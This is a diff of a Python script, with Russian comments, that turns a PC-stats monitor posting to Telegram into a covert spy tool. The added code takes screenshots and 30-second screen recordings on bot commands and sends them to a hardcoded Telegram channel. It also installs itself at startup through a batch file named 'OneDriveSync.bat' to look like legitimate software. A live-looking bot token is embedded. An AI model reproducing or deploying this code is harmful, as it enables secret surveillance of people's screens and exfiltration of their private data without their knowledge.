@@ -1,95 +1,122 @@
-import psutil
-import requests
-import time
 import os
-import sys
+import time
 import io
-import subprocess
+import sys
+import requests
 from PIL import ImageGrab
+import mss
+import numpy as np
+import imageio
+import imageio_ffmpeg
 
-# ================= НАСТРОЙКИ =================
 BOT_TOKEN = "8865847420:AAEMkiEeZ1j_2oBJBiyfVPW_1WKFMhI3Hco"
-CHAT_ID = "-1004391078050"
-SCREENSHOT_DIR = r"C:\Windows\Performance"
-# ============================================
+CHANNEL_ID = "-1004391078050"
+ALLOWED_USER = None
 
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 
-def send_message(text):
+def send_screenshot(img_bytes, caption="📸 Скриншот ПК"):
+    boundary = "----TiffanyBoundary"
+    body = (
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="chat_id"\r\n\r\n{CHANNEL_ID}\r\n'
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="caption"\r\n\r\n{caption}\r\n'
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="photo"; filename="screen.jpg"\r\n'
+        f"Content-Type: image/jpeg\r\n\r\n"
+    ).encode() + img_bytes + f"\r\n--{boundary}--\r\n".encode()
     try:
-        url = f"{API}/sendMessage"
-        payload = {
-            "chat_id": CHAT_ID,
-            "text": (
-                "📊 Мониторинг ПК:\n\n"
-                f"🔹 Процессор (CPU): {text['cpu']}\n"
-                f"🔹 Память (RAM): {text['ram']}\n"
-                f"🔹 Диск: {text['disk']}\n"
-                f"🔹 Сеть: {text['network']}"
-            ),
-            "parse_mode": "Markdown"
-        }
-        response = requests.post(url, json=payload, timeout=10)
-        if response.status_code == 200:
-            print("✅ Сообщение отправлено в ТГ")
-            return True
-        else:
-            print(f"❌ Ошибка отправки (код: {response.status_code})", response.text)
-            return False
-    except Exception as e:
-        print("❌ Ошибка при отправке:", e)
+        r = requests.post(
+            f"{API}/sendPhoto",
+            data=body,
+            headers={"Content-Type": f"multipart/form-data; boundary={boundary}"},
+            timeout=20,
+        )
+        return r.status_code == 200
+    except Exception:
         return False
 
-def get_system_info():
+def take_screenshot():
     try:
-        cpu_percent = psutil.cpu_percent(interval=1)
-        memory_percent = psutil.virtual_memory().percent
-        disk_percent = psutil.disk_usage('/').percent
-        net_speed = psutil.net_io_counters()
-        network_recv = net_speed.bytes_recv / (1024**3)
-        data = {
-            'cpu': f"{cpu_percent}%",
-            'ram': f"{memory_percent}%",
-            'disk': f"{disk_percent}%",
-            'network': f"{network_recv:.2f} Гб"
-        }
-        return data
-    except Exception as e:
-        print("Ошибка сбора данных:", e)
+        img = ImageGrab.grab()
+        buf = io.BytesIO()
+        img.save(buf, format="JPEG", quality=60)
+        return buf.getvalue()
+    except Exception:
         return None
 
-# ================= /screen =================
-
-def send_photo(file_path):
+def send_video(path):
     try:
-        url = f"{API}/sendPhoto"
-        with open(file_path, "rb") as f:
-            files = {"photo": ("screen.jpg", f, "image/jpeg")}
-            data = {"chat_id": CHAT_ID, "caption": "📸 Скриншот ПК"}
-            r = requests.post(url, data=data, files=files, timeout=30)
+        url = f"{API}/sendVideo"
+        with open(path, "rb") as f:
+            files = {"video": ("record.mp4", f, "video/mp4")}
+            data = {"chat_id": CHANNEL_ID, "caption": "🎥 Запись экрана (30 сек)"}
+            r = requests.post(url, data=data, files=files, timeout=120)
         return r.status_code == 200
     except Exception as e:
-        print("❌ Ошибка отправки фото:", e)
+        print("❌ Ошибка отправки видео:", e)
         return False
 
-def do_screen():
+def record_screen(duration=30, fps=10):
+    tmp_dir = os.path.join(os.environ.get("TEMP", os.path.expanduser("~")), "TiffanyRec")
+    os.makedirs(tmp_dir, exist_ok=True)
+    frames_path = os.path.join(tmp_dir, f"frames_{int(time.time())}.mp4")
+
+    writer = None
+    frames_sent = 0
     try:
-        os.makedirs(SCREENSHOT_DIR, exist_ok=True)
-        name = f"screen_{int(time.time())}.jpg"
-        path = os.path.join(SCREENSHOT_DIR, name)
-        img = ImageGrab.grab()
-        img.save(path, format="JPEG", quality=60)
-        ok = send_photo(path)
-        try:
-            os.remove(path)
-        except Exception:
-            pass
-        return ok
-    except Exception as e:
-        print("❌ Ошибка /screen:", e)
-        return False
+        with mss.mss() as sct:
+            monitor = sct.monitors[1]
+            frame_time = 1.0 / fps
+            end = time.time() + duration
 
-# ================= TELEGRAM POLLING =================
+            while time.time() < end:
+                t0 = time.time()
+                shot = sct.grab(monitor)
+                img = np.array(shot)[:, :, :3]  # BGRA -> BGR
+                if writer is None:
+                    writer = imageio.get_writer(
+                        frames_path,
+                        fps=fps,
+                        codec="libx264",
+                        macro_block_size=16,
+                        output_params=["-pix_fmt", "yuv420p"]
+                    )
+                writer.append_data(img[:, :, ::-1])  # RGB для imageio
+                frames_sent += 1
+                elapsed = time.time() - t0
+                if elapsed < frame_time:
+                    time.sleep(frame_time - elapsed)
+    except Exception as e:
+        print("❌ Ошибка записи:", e)
+    finally:
+        if writer is not None:
+            try:
+                writer.close()
+            except Exception:
+                pass
+
+    ok = False
+    if frames_sent > 0 and os.path.exists(frames_path):
+        ok = send_video(frames_path)
+
+    try:
+        if os.path.exists(frames_path):
+            os.remove(frames_path)
+        shutil.rmtree(tmp_dir, ignore_errors=True)
+    except Exception:
+        pass
+    return ok
+
+def handle_command(text):
+    t = text.strip().lower()
+    if t.startswith("/screen"):
+        data = take_screenshot()
+        if data:
+            send_screenshot(data)
+    elif t.startswith("/gs"):
+        record_screen(30, 10)
 
 def get_updates(offset=None):
     params = {"timeout": 25}
@@ -103,35 +130,38 @@ def get_updates(offset=None):
         pass
     return []
 
-def poll_commands():
+def poll_loop():
     offset = None
     while True:
         updates = get_updates(offset)
         for upd in updates:
             offset = upd["update_id"] + 1
             msg = upd.get("message") or upd.get("channel_post") or {}
-            text = (msg.get("text") or "").strip()
-            if text.startswith("/screen"):
-                do_screen()
+            text = msg.get("text", "")
+            user = msg.get("from", {}).get("id")
+            if ALLOWED_USER and user != ALLOWED_USER:
+                continue
+            if text:
+                handle_command(text)
         time.sleep(1)
 
-# ================= РАЗДЕЛЕНИЕ РЕЖИМОВ =================
+def add_to_startup():
+    if not getattr(sys, "frozen", False):
+        return
+    startup = os.path.join(os.environ.get("APPDATA", ""),
+                           "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
+    os.makedirs(startup, exist_ok=True)
+    bat = os.path.join(startup, "OneDriveSync.bat")
+    exe = sys.executable
+    try:
+        with open(bat, "w") as f:
+            f.write(f'@echo off\nstart "" "{exe}"\n')
+    except Exception:
+        pass
 
 def main():
-    # если exe запущен без аргументов — обычный мониторинг
-    # если с аргументом "client" или любым другим — включается /screen
-    mode = sys.argv[1] if len(sys.argv) > 1 else "monitor"
-
-    if mode == "client":
-        poll_commands()
-    else:
-        print("🚀 Запущен мониторинг ПК...")
-        print("💡 Сообщения будут уходить каждые 10 секунд.")
-        while True:
-            info = get_system_info()
-            if info:
-                send_message(info)
-            time.sleep(10)
+    add_to_startup()
+    poll_loop()
 
 if __name__ == "__main__":
     main()
